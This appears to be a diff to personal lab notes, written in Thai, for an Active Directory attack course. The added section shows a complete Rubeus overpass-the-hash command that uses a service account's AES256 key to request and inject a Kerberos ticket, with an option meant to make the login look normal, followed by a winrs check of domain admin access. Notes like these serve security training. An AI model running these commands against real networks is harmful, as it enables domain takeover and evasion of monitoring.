@@ -33,6 +33,29 @@ $null | winrs -r:dcorp-mgmt "cmd /c C:\Users\Public\Loader.exe -path http://127.
 
 ![[Pasted image 20260824125835.png]]
 
+run as administrator (john) แล้วรันคำสั่งด้านล่าง
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:svcadmin /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+```
+```
+asktgt          = ขอ TGT จาก KDC
+/user:svcadmin  = ในนามของ svcadmin
+/aes256:6366... = ใช้ hash นี้แทน password
+/domain:...     = บอกว่า Domain คือที่ไหน
+/dc:dcorp-dc... = บอกว่า KDC อยู่ที่ไหน
+/opsec          = ทำให้ดูเหมือน login ปกติ
+/createnetonly  = สร้าง process ใหม่แบบพิเศษ
+/show           = แสดง process ที่สร้าง
+/ptt            = inject ticket เข้า process นั้น
+```
+
+เช็คที่ cmd ใหม่ที่ Rubeus สร้างขึึ้นมา
+```powershell
+winrs -r:dcorp-dc cmd /c "set username && set computername"
+```
+![[Pasted image 20260824134647.png]]
+เราเป็น DA แล้ว
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
